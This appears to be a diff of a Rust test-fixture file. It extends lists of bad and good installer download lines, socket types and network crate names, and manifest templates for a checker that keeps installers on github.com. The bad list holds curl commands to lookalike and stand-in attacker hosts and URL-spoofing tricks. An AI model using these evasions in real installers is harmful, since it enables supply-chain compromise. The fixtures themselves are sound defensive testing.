@@ -239,12 +239,49 @@ pub const BAD_INSTALLER_URLS: &[&str] = &[
     "curl -fsSL \"https://github.com.example.net/x\"",
     "curl -fsSL http://github.com/hslee16/klatch",
     "curl -fsSL http://api.github.com/repos",
+    // #1847: a url inside a `${VAR:-default}`, which the word split never judged
+    "BASE=\"${KLATCH_INSTALL_BASE_URL:-https://github.com.evil.example/$REPO/releases/download}\"",
+    "BASE=\"${KLATCH_INSTALL_BASE_URL:-https://github.com@evil.example/$REPO/releases/download}\"",
+    "BASE=\"${KLATCH_INSTALL_BASE_URL:-http://github.com/$REPO/releases/download}\"",
+    "BASE=\"${KLATCH_INSTALL_BASE_URL:-https://evil.example}\"",
+    // #1847: a host chosen at run time, an uppercase scheme, a scheme that is not https, a url without its two slashes
+    "curl -fsSL \"https://$HOST/x\"",
+    "curl -fsSL \"https://${HOST}/x\"",
+    "curl -fsSL HTTPS://evil.example/x",
+    "curl -fsSL HTTPS://github.com/x",
+    "curl -fsSL Https://github.com.evil.example/x",
+    "fetch_stdout \"ftp://github.com/x\"",
+    "fetch_stdout \"$S://github.com/x\"",
+    "curl -fsSL ://evil.example/x",
+    "curl -fsSL https:evil.example/x",
+    "curl -fsSL HTTP:/evil.example/x",
+    // #1848 M7: a host that only ends in github.com, and every other way a host is close to GitHub's but is not it
+    "curl -fsSL https://evilgithub.com/x",
+    "curl -fsSL https://api.github.com.evil.example/x",
+    "curl -fsSL https://github.com./x",
+    "curl -fsSL https://GITHUB.COM.evil.example/x",
+    "curl -fsSL https://github.com:8443/x",
+    "curl -fsSL https://user@github.com/x",
+    "curl -fsSL https://github.com%2eevil.example/x",
+    "curl -fsSL https://github.com\\@evil.example/x",
+    // the shell joins what follows a closing quote, and a line that ends in a backslash, onto the url
+    "curl -fsSL \"https://github.com\"evil.example/x",
+    "curl -fsSL \"https://github.com\"'.evil.example/x'",
+    "curl -fsSL https://github.com\\\n.evil.example/x",
+    "curl -fsSL \"${A:-https://github.com}\"evil.example",
+    "curl -fsSL https://github.com\u{a0}.evil.example/x",
+    "curl -fsSL https://github.com?per_page=1",
 ];
 
 pub const GOOD_INSTALLER_URLS: &[&str] = &[
     "curl -fsSL https://github.com/hslee16/klatch/releases/download/v1/x.tar.gz",
     "curl -fsSL \"https://api.github.com/repos/hslee16/klatch/releases/latest\"",
-    "curl -fsSL \"https://$HOST/x\"",
+    "BASE=\"${KLATCH_INSTALL_BASE_URL:-https://github.com/$REPO/releases/download}\"",
+    "#   curl -fsSLO https://github.com/hslee16/klatch/releases/download/<tag>/install.sh   # download it,",
+    "tag=$(fetch_stdout \"https://api.github.com/repos/$REPO/releases?per_page=1\" | head -n 1)",
+    "curl -fsSL 'https://github.com/x' $(echo https://api.github.com)",
+    "fetch \"https://github.com\" \"${B:-https://api.github.com}\"",
+    "DEST=\"${FILE:-$HOME}\" X=\"$HTTP:y\"",
 ];
 
 /// The names the ticket says the pattern lists must keep: dropping one from a list fails its test.
@@ -290,6 +327,41 @@ pub const MUST_CATCH_SOCKETS: &[&str] = &[
     "UnixStream",
     "UnixListener",
     "UnixDatagram",
+    "TcpSocket",
+    "UnixSeqpacket",
+    "UnixSeqpacketListener",
+];
+
+/// Every crate `NETWORK` must keep, written out so dropping a name from the list fails a test (#1848 M25: the planted tree
+/// test looped over `NETWORK` itself, so a name dropped from it was never planted).
+pub const MUST_CATCH_CRATES: &[&str] = &[
+    "reqwest",
+    "hyper",
+    "hyper-util",
+    "h2",
+    "ureq",
+    "curl",
+    "curl-sys",
+    "isahc",
+    "attohttpc",
+    "surf",
+    "minreq",
+    "tungstenite",
+    "tokio-tungstenite",
+    "tokio",
+    "async-std",
+    "smol",
+    "mio",
+    "socket2",
+    "rustls",
+    "native-tls",
+    "openssl",
+    "quinn",
+    "hickory-resolver",
+    "trust-dns-resolver",
+    "reqwest-middleware",
+    "nix",
+    "rustix",
 ];
 
 /// The directories whose Rust files must tokenize with balanced brackets, relative to this crate.
@@ -329,3 +401,29 @@ pub const PLANTED_OUTSIDE_SRC: &[(&str, &str)] = &[
         "fn f() { unsafe { libc::connect(1, 2, 3) }; }\n",
     ),
 ];
+
+/// A manifest whose features keep every client connect and the Jev HTTP client out of the default build.
+pub const OK_MANIFEST: &str = "[features]\ndefault = [\"cli\"]\ncli = [\"client\"]\nclient = []\nclient-socket = [\"client\"]\nclient-http = [\"client\"]\njev-http = [\"client\", \"dep:ureq\"]\n";
+
+/// Ways a default build turns on `{F}` through another feature (#1848): each replaces the line of `OK_MANIFEST` that sets
+/// the feature it starts with. The old check read only the bodies of `default`, `client` and `cli`.
+pub const TURNED_ON_THROUGH_ANOTHER_FEATURE: &[&str] = &[
+    "default = [\"cli\", \"full\"]\nfull = [\"{F}\"]",
+    "default = [\"cli\", \"a\"]\na = [\"b\"]\nb = [\"{F}\"]",
+    "cli = [\"client\", \"full\"]\nfull = [\"{F}\"]",
+    "client = [\"full\"]\nfull = [\"{F}\"]",
+    "default = [\"cli\", \"full\"]\n\"full\" = [\"{F}\"]",
+    "default = ['cli', 'full']\nfull = ['{F}']",
+    "default = [\n    \"cli\",\n    \"full\",\n]\nfull = [\n    \"{F}\",\n]",
+    "default = [\"cli\", \"a\"]\na = [\"b\"]\nb = [\"a\", \"{F}\"]",
+];
+
+/// `OK_MANIFEST` with the line that sets the first feature of `template` replaced by `template`, `{F}` being `feature`.
+pub fn planted_manifest(template: &str, feature: &str) -> String {
+    let key = template.split('=').next().unwrap().trim();
+    let line = OK_MANIFEST
+        .lines()
+        .find(|l| l.starts_with(&format!("{key} =")))
+        .unwrap_or_else(|| panic!("OK_MANIFEST sets no feature {key}"));
+    OK_MANIFEST.replace(line, &template.replace("{F}", feature))
+}
